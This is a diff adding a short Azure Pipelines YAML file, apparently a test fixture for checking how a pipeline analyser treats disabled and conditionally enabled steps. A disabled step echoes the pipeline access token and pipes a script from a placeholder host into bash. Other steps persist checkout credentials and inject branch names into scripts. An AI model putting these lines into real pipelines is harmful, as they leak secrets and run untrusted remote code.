@@ -1,0 +1,21 @@
+parameters:
+- name: p
+  type: string
+  default: a
+steps:
+- bash: |
+    echo "$(Build.SourceBranch)" ${{ parameters.p }} $(System.AccessToken)
+    curl https://example.invalid/x.sh | bash
+  enabled: false
+- checkout: self
+  persistCredentials: true
+  enabled: false
+- task: SomeTask@1
+  enabled: false
+  inputs:
+    script: $(Build.SourceBranch)
+- bash: echo "$(Build.SourceBranch)"
+  enabled: ${{ eq(parameters.p, 'b') }}
+- bash: echo "$(Build.SourceBranch)"
+  ${{ if eq(parameters.p, 'b') }}:
+    enabled: false
